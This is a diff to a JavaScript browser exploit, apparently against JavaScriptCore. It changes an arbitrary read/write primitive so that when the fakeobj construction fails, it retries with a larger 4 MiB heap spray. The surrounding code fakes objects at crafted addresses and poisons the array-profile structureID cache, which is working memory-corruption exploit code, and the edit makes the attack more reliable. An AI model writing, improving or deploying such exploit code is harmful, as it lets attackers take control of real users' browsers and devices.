@@ -194,7 +194,17 @@ const arw = {
       const fake_addr = container_addr.add(0x10);
       logger.debug(`fake_addr: ${fake_addr}`);
 
-      const fake = fakeobj(fake_addr);
+      let fake;
+      try {
+        fake = fakeobj(fake_addr);
+      } catch (err) {
+        // The fast path starts with a smaller spray to stay under the
+        // browser's heap limit; if the groom misses with it, retry once at
+        // the proven 4 MiB size before surfacing the failure.
+        logger.warn(`fakeobj failed (${err.message}); retrying once with 4 MiB spray`);
+        globalThis.WOBKOT_SPRAY_LEN = 0x400000;
+        fake = fakeobj(fake_addr);
+      }
       const dummy = new Uint32Array(7);
 
       // caches fake structureID into OpGetByVal.m_arrayProfile.m_lastSeenStructureID.
